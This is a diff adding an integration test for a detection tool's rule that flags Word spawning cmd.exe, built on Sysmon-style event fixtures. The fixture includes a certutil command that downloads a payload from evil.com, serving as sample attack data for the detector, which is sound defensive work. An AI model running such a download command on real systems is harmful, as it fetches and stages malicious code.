@@ -292,6 +292,124 @@ def test_detect_with_json_output() -> None:
     assert len(data[0]["evidence"]) == 6
 
 
+def test_detect_windows_command_shell_rule_integration() -> None:
+    """WindowsCommandShellRule must run through the normal CLI detect pipeline.
+
+    Ingests native Sysmon EVTX-converted JSON records (Event.System /
+    Event.EventData.Data envelope) for WINWORD.EXE -> cmd.exe with certutil,
+    runs detection, and verifies the rule produces an alert with full
+    parent + child evidence.
+
+    The fixture uses the native Sysmon shape so that reader_for() ->
+    _sniff_sysmon_or_jsonl() selects SysmonReader, _source_from_reader()
+    returns "sysmon", and normalize() uses the Sysmon Event ID / field
+    extraction path (ProcessGuid / ParentProcessGuid from EventData.Data).
+    """
+    workdir = _make_tmpdir()
+    db_path = workdir / "wcs.db"
+    input_file = workdir / "sysmon.jsonl"
+
+    def _sysmon_event(
+        event_id: int,
+        computer: str,
+        system_time: str,
+        process_guid: str,
+        parent_process_guid: str | None,
+        process_id: int,
+        parent_process_id: int | None,
+        image: str,
+        command_line: str,
+        user: str = "user-1",
+    ) -> dict:
+        data_items = [
+            {"Name": "ProcessGuid", "#text": process_guid},
+            {"Name": "ParentProcessGuid", "#text": parent_process_guid or ""},
+            {"Name": "ProcessId", "#text": str(process_id)},
+            {
+                "Name": "ParentProcessId",
+                "#text": str(parent_process_id)
+                if parent_process_id is not None
+                else "",
+            },
+            {"Name": "Image", "#text": image},
+            {"Name": "CommandLine", "#text": command_line},
+            {"Name": "User", "#text": user},
+        ]
+        return {
+            "Event": {
+                "System": {
+                    "EventID": event_id,
+                    "Computer": computer,
+                    "TimeCreated": {"SystemTime": system_time},
+                },
+                "EventData": {"Data": data_items},
+            }
+        }
+
+    events = [
+        _sysmon_event(
+            event_id=1,
+            computer="WORKSTATION-01",
+            system_time="2024-01-01T00:00:00Z",
+            process_guid="{BBBB-2222-2222-2222-222222222222}",
+            parent_process_guid=None,
+            process_id=1001,
+            parent_process_id=None,
+            image="C:\\Windows\\System32\\WINWORD.EXE",
+            command_line="WINWORD.EXE /document",
+        ),
+        _sysmon_event(
+            event_id=1,
+            computer="WORKSTATION-01",
+            system_time="2024-01-01T00:00:01Z",
+            process_guid="{AAAA-1111-1111-1111-111111111111}",
+            parent_process_guid="{BBBB-2222-2222-2222-222222222222}",
+            process_id=2001,
+            parent_process_id=1001,
+            image="C:\\Windows\\System32\\cmd.exe",
+            command_line="cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
+        ),
+    ]
+    input_file.write_text("\n".join(json.dumps(e) for e in events) + "\n")
+
+    result = _run_cli("--db-path", str(db_path), "ingest", str(input_file))
+    assert result.returncode == 0
+
+    output_file = workdir / "detections.json"
+    result = _run_cli("--db-path", str(db_path), "detect", "--output", str(output_file))
+    assert result.returncode == 0
+    assert output_file.exists()
+
+    with open(output_file, "r", encoding="utf-8") as fh:
+        data = json.load(fh)
+
+    assert isinstance(data, list)
+    wcs_alerts = [
+        d
+        for d in data
+        if d["rule_id"] == "sentinelforge.detection.windows_command_shell"
+    ]
+    assert len(wcs_alerts) == 1, f"Expected 1 WCS alert, got {len(wcs_alerts)}: {data}"
+
+    alert = wcs_alerts[0]
+    assert alert["metadata"]["indicators"] == ["certutil_download"]
+    assert alert["metadata"]["parent_name"] == "winword"
+    assert alert["metadata"]["parent_pid"] == 1001
+    assert alert["metadata"]["child_pid"] == 2001
+    assert alert["metadata"]["child_host"] == "WORKSTATION-01"
+    assert alert["metadata"]["host"] == "WORKSTATION-01"
+    assert alert["metadata"]["confidence"] == "high"
+    assert len(alert["evidence"]) == 2  # parent + child
+    assert alert["evidence"][0]["raw"]["Event"]["System"]["EventID"] == 1
+    assert alert["evidence"][1]["raw"]["Event"]["System"]["EventID"] == 1
+    assert (
+        alert["evidence"][0]["raw"]["Event"]["System"]["Computer"] == "WORKSTATION-01"
+    )
+    assert (
+        alert["evidence"][1]["raw"]["Event"]["System"]["Computer"] == "WORKSTATION-01"
+    )
+
+
 # ---------------------------------------------------------------------------
 # Evaluation
 # ---------------------------------------------------------------------------
